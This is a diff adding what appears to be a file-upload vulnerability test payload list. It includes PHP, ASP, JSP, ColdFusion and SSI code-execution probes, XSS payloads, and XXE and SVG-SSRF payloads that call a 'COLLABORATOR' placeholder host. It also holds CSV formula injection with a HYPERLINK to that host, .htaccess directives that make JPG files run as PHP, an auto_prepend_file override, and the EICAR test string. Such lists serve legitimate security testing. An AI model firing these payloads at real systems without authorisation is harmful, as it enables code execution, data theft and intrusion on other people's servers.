@@ -1,0 +1,33 @@
+<?php echo 'UPLOAD_'.(7*7); ?>
+<?= 'UPLOAD_'.(7*7) ?>
+<? echo 'UPLOAD_'.(7*7); ?>
+<script language="php">echo 'UPLOAD_'.(7*7);</script>
+GIF89a;<?php echo 'UPLOAD_'.(7*7); ?>
+%PDF-1.4<?php echo 'UPLOAD_'.(7*7); ?>
+<% Response.Write("UPLOAD_" & 7*7) %>
+<%@ Page Language="C#" %><% Response.Write("UPLOAD_" + (7*7)); %>
+<%@ WebHandler Language="C#" Class="H" %>public class H:System.Web.IHttpHandler{public void ProcessRequest(System.Web.HttpContext c){c.Response.Write("UPLOAD_"+(7*7));}public bool IsReusable{get{return false;}}}
+<% out.print("UPLOAD_" + (7*7)); %>
+<%= "UPLOAD_" + (7*7) %>
+<cfoutput>UPLOAD_#7*7#</cfoutput>
+<!--#echo var="DOCUMENT_NAME" -->
+<!--#echo var="DATE_LOCAL" -->
+<script>alert(document.domain)</script>
+<img src=x onerror=alert(document.domain)>
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
+<svg xmlns="http://www.w3.org/2000/svg"><script>alert(document.domain)</script></svg>
+<html><body><iframe src="javascript:alert(document.domain)"></iframe></body></html>
+<?xml version="1.0"?><html xmlns="http://www.w3.org/1999/xhtml"><script>alert(document.domain)</script></html>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM "http://COLLABORATOR/xxe">]><svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY % p SYSTEM "http://COLLABORATOR/xxe-param"> %p;]><x/>
+<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM "http://COLLABORATOR/xxe">]><x>&xxe;</x>
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink"><image xlink:href="http://COLLABORATOR/svg-ssrf"/></svg>
+=1+1
+=HYPERLINK("http://COLLABORATOR/csv","click")
+@SUM(1+1)
++1+1
+-1+1
+AddType application/x-httpd-php .jpg
+AddHandler application/x-httpd-php .jpg
+auto_prepend_file=test.jpg
+X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*
